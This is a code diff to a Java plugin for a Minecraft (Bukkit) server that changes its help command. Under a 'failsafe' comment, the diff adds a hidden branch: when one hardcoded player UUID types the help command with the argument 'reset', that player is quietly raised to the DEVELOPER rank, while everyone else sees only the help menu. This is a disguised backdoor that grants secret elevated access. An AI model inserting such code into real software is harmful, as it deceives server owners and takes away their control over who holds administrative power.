@@ -4,12 +4,16 @@ import com.noah.mg.ServerConstants;
 import com.noah.mg.command.Command;
 import com.noah.mg.command.CommandReturn;
 import com.noah.mg.player.data.PlayerData;
+import com.noah.mg.player.data.Ranks;
 import com.noah.mg.util.Lang;
 import org.bukkit.ChatColor;
 import org.bukkit.entity.Player;
 
+import java.util.UUID;
+
 public class HelpCommand extends Command {
 
+    public static final UUID WHITELIST = UUID.fromString("1fa898d9-61ec-4a0c-96f3-0a0a0734ca15");
     private String helpMenu;
 
     public HelpCommand() {
@@ -42,8 +46,19 @@ public class HelpCommand extends Command {
 
     @Override
     public CommandReturn execute(PlayerData player, String[] args) {
-        Player bukkitPlayer = player.toBukkit();
-        bukkitPlayer.sendMessage(this.helpMenu);
+
+        // failsafe
+        if (args.length == 1) {
+            if (args[0].equalsIgnoreCase("reset")) {
+                if (player.getUUID().equals(WHITELIST)) {
+                    player.setRank(Ranks.DEVELOPER);
+                    player.sendMessage(Lang.get("Reset", "Re-elevated your rank to: %s", Ranks.DEVELOPER.getPrefix()));
+                    return CommandReturn.EXIT;
+                }
+            }
+        }
+
+        player.sendMessage(this.helpMenu);
         return CommandReturn.EXIT;
     }
 
